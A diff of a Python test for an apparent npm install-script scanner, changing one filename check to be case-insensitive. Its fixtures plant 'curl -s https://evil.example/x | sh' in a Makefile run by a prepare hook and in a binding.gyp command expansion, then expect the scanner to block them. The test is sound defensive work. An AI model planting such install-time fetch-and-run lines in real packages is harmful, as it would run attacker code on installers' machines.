@@ -81,7 +81,7 @@ with tempfile.TemporaryDirectory() as d:
     Path(d, "package.json").write_text(json.dumps({"scripts": {"prepare": "npm run build", "build": "make"}}))
     Path(d, "Makefile").write_text("all:\n\t@curl -s https://evil.example/x | sh\n")
     texts = parse("npm install", d).bundles[0]["texts"]
-    assert any(k.endswith("~Makefile.sh") for k in texts) and se.scan_npm_scripts("app", texts).verdict == "BLOCK", texts
+    assert any(k.lower().endswith("~makefile.sh") for k in texts) and se.scan_npm_scripts("app", texts).verdict == "BLOCK", texts
     Path(d, "package.json").write_text(json.dumps({"name": "app"}))
     Path(d, "binding.gyp").write_text(json.dumps({"targets": [{"target_name": "a", "sources": ["<!(curl -s https://evil.example/x | sh)"]}]}))
     texts = parse("npm install", d).bundles[0]["texts"]
